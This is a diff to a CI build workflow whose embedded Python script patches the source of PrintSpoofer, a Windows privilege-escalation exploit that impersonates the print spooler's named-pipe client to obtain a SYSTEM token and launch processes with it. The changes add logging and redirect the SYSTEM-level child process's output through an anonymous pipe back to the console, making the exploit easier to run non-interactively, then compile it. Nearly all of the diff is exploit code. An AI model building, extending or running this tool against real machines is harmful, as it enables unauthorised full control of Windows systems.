@@ -157,18 +157,6 @@ jobs:
                         '\tPlog(L"connect event=%p err=%lu", hSpoolPipeEvent, GetLastError());\n'
                         '\tif (!hSpoolPipeEvent)', 1)
 
-          s = s.replace('// The FILE_FLAG_OVERLAPPED flag is what allows us to create an async pipe.',
-                        'Plog(L"fullname=%s", pwszPipeFullname);\n\t// The FILE_FLAG_OVERLAPPED flag is what allows us to create an async pipe.', 1)
-
-          s = s.replace('wprintf(L"InitializeSecurityDescriptor() failed. Error: %d\\n", GetLastError());',
-                        'Plog(L"InitSD failed %lu", GetLastError());\n\t\twprintf(L"InitializeSecurityDescriptor() failed. Error: %d\\n", GetLastError());', 1)
-
-          s = s.replace('wprintf(L"ConvertStringSecurityDescriptorToSecurityDescriptor() failed. Error: %d\\n", GetLastError());',
-                        'Plog(L"ConvertSDDL failed %lu", GetLastError());\n\t\twprintf(L"ConvertStringSecurityDescriptorToSecurityDescriptor() failed. Error: %d\\n", GetLastError());', 1)
-
-          s = s.replace('wprintf(L"CreateNamedPipe() failed. Error: %d\\n", GetLastError());',
-                        'Plog(L"CreateNamedPipe failed %lu", GetLastError());\n\t\twprintf(L"CreateNamedPipe() failed. Error: %d\\n", GetLastError());', 1)
-
           s = s.replace(
               r'StringCchPrintf(pwszCaptureServer, MAX_PATH, L"\\\\%ws/pipe/%ws", pwszComputerName, pwszPipeName);',
               r'StringCchPrintf(pwszCaptureServer, MAX_PATH, L"\\\\%ws/pipe/%ws", pwszComputerName, pwszPipeName);'
@@ -177,28 +165,48 @@ jobs:
           s = s.replace('RpcTryExcept', 'Plog(L"rpc enter");\n\tRpcTryExcept', 1)
           s = s.replace('RpcEndExcept', 'RpcEndExcept\n\tPlog(L"rpc exit");', 1)
 
-          probe = ('Plog(L"wait start");\n'
-                   '\tdwWait = WaitForSingleObject(hSpoolPipeEvent, 20000);\n'
-                   '\tPlog(L"wait result=%lu", dwWait);\n'
-                   '\tif (dwWait != WAIT_OBJECT_0)\n'
-                   '\t{\n'
-                   '\t\tWCHAR wszCn[MAX_COMPUTERNAME_LENGTH + 1] = { 0 };\n'
-                   '\t\tDWORD nCn = MAX_COMPUTERNAME_LENGTH + 1;\n'
-                   '\t\tif (GetComputerName(wszCn, &nCn))\n'
-                   '\t\t{\n'
-                   '\t\t\tWCHAR wszP[MAX_PATH] = { 0 };\n'
-                   '\t\t\tStringCchPrintf(wszP, MAX_PATH, L"\\\\\\\\%ws/pipe/%ws\\\\pipe\\\\spoolss", wszCn, pwszPipeName);\n'
-                   '\t\t\tHANDLE hp = CreateFileW(wszP, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
-                   '\t\t\tPlog(L"probe unc %s handle=%p err=%lu", wszP, hp, GetLastError());\n'
-                   '\t\t\tif (hp != INVALID_HANDLE_VALUE) CloseHandle(hp);\n'
-                   '\t\t}\n'
-                   '\t\tWCHAR wszL[MAX_PATH] = { 0 };\n'
-                   '\t\tStringCchPrintf(wszL, MAX_PATH, L"\\\\\\\\.\\\\pipe\\\\%ws\\\\pipe\\\\spoolss", pwszPipeName);\n'
-                   '\t\tHANDLE hl = CreateFileW(wszL, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
-                   '\t\tPlog(L"probe local %s handle=%p err=%lu", wszL, hl, GetLastError());\n'
-                   '\t\tif (hl != INVALID_HANDLE_VALUE) CloseHandle(hl);\n'
-                   '\t}\n')
-          s = s.replace('dwWait = WaitForSingleObject(hSpoolPipeEvent, 5000);', probe, 1)
+          s = s.replace('dwWait = WaitForSingleObject(hSpoolPipeEvent, 5000);',
+                        'Plog(L"wait start");\n\tdwWait = WaitForSingleObject(hSpoolPipeEvent, 5000);\n\tPlog(L"wait result=%lu", dwWait);', 1)
+
+          s = s.replace('BOOL bResult = FALSE;',
+                        'BOOL bResult = FALSE;\n\tHANDLE hRd = INVALID_HANDLE_VALUE;\n'
+                        '\tHANDLE hWr = INVALID_HANDLE_VALUE;\n\tSECURITY_ATTRIBUTES psa = { 0 };', 1)
+
+          si_old = ('ZeroMemory(&si, sizeof(STARTUPINFO));\n'
+                    '\tsi.cb = sizeof(STARTUPINFO);\n'
+                    '\tsi.lpDesktop = const_cast<wchar_t*>(L"WinSta0\\\\Default");')
+          si_new = si_old + '\n' + (
+                    '\tpsa.nLength = sizeof(psa);\n'
+                    '\tpsa.bInheritHandle = TRUE;\n'
+                    '\tif (!CreatePipe(&hRd, &hWr, &psa, 0))\n'
+                    '\t\tPlog(L"CreatePipe failed %lu", GetLastError());\n'
+                    '\telse\n'
+                    '\t\tSetHandleInformation(hRd, HANDLE_FLAG_INHERIT, 0);\n'
+                    '\tsi.dwFlags |= STARTF_USESTDHANDLES;\n'
+                    '\tsi.hStdOutput = hWr;\n'
+                    '\tsi.hStdError = hWr;\n'
+                    '\tdwCreationFlags &= ~CREATE_NEW_CONSOLE;')
+          s = s.replace(si_old, si_new, 1)
+
+          s = s.replace('g_pwszCommandLine, NULL, NULL, g_bInteractWithConsole, dwCreationFlags',
+                        'g_pwszCommandLine, NULL, NULL, TRUE, dwCreationFlags', 1)
+
+          drain = (
+                    '\tif (hWr != INVALID_HANDLE_VALUE) { CloseHandle(hWr); hWr = INVALID_HANDLE_VALUE; }\n'
+                    '\tif (hRd != INVALID_HANDLE_VALUE)\n'
+                    '\t{\n'
+                    '\t\tchar ob[1024];\n'
+                    '\t\tDWORD rd = 0;\n'
+                    '\t\tDWORD wb = 0;\n'
+                    '\t\twhile (ReadFile(hRd, ob, 900, &rd, NULL) && rd > 0)\n'
+                    '\t\t{\n'
+                    '\t\t\tob[rd] = 0;\n'
+                    '\t\t\tWriteFile(GetStdHandle(STD_OUTPUT_HANDLE), ob, rd, &wb, NULL);\n'
+                    '\t\t\tPlog(L"out: %S", ob);\n'
+                    '\t\t}\n'
+                    '\t\tCloseHandle(hRd);\n'
+                    '\t\thRd = INVALID_HANDLE_VALUE;\n'
+                    '\t}\n')
 
           s = s.replace('wprintf(L"ImpersonateNamedPipeClient(). Error: %d\\n", GetLastError());',
                         'Plog(L"impersonate failed %lu", GetLastError());\n\t\twprintf(L"ImpersonateNamedPipeClient(). Error: %d\\n", GetLastError());', 1)
@@ -207,26 +215,30 @@ jobs:
                         'Plog(L"createproc failed %lu", GetLastError());\n\t\t\twprintf(L"CreateProcessAsUser() failed. Error: %d\\n", GetLastError());', 1)
 
           s = s.replace('wprintf(L"[+] CreateProcessAsUser() OK\\n");',
-                        'Plog(L"createproc ok");\n\t\twprintf(L"[+] CreateProcessAsUser() OK\\n");', 1)
+                        'Plog(L"createproc ok");\n' + drain + '\t\twprintf(L"[+] CreateProcessAsUser() OK\\n");', 1)
+
+          s = s.replace('if (hSystemToken)\n\t\tCloseHandle(hSystemToken);',
+                        'if (hRd != INVALID_HANDLE_VALUE)\n\t\tCloseHandle(hRd);\n'
+                        '\tif (hWr != INVALID_HANDLE_VALUE)\n\t\tCloseHandle(hWr);\n'
+                        '\tif (hSystemToken)\n\t\tCloseHandle(hSystemToken);', 1)
 
           s = s.replace('return DoMain();',
-                        'DWORD dwR = DoMain();\n\tPlog(L"wmain done %lu", dwR);\n\tSleep(20000);\n\treturn dwR;', 1)
+                        'DWORD dwR = DoMain();\n\tPlog(L"wmain done %lu", dwR);\n\tSleep(3000);\n\treturn dwR;', 1)
 
           assert s.count('LoadBatchCmd') == 2
-          assert 'fullname=' in s
-          assert 'names: target=' in s
-          assert 'wait result=' in s
           assert 'create pipe handle=' in s
           assert 'connect event=' in s
-          assert 'wmain done' in s
+          assert 'CreatePipe failed' in s
+          assert 'out: %S' in s
           assert 'createproc ok' in s
+          assert 'wmain done' in s
           assert s.count('Plog(L"rpc enter")') == 1
           assert s.count('Plog(L"rpc exit")') == 1
           open(p, "w", encoding="utf-8").write(s)
           PYEOF
           python patch.py
           grep -c FixUnwind PrintSpoofer/PrintSpoofer.cpp
-          grep -c spoolss PrintSpoofer/PrintSpoofer.cpp
+          grep -c 'out: %S' PrintSpoofer/PrintSpoofer.cpp
 
       - name: CRT define
         shell: bash
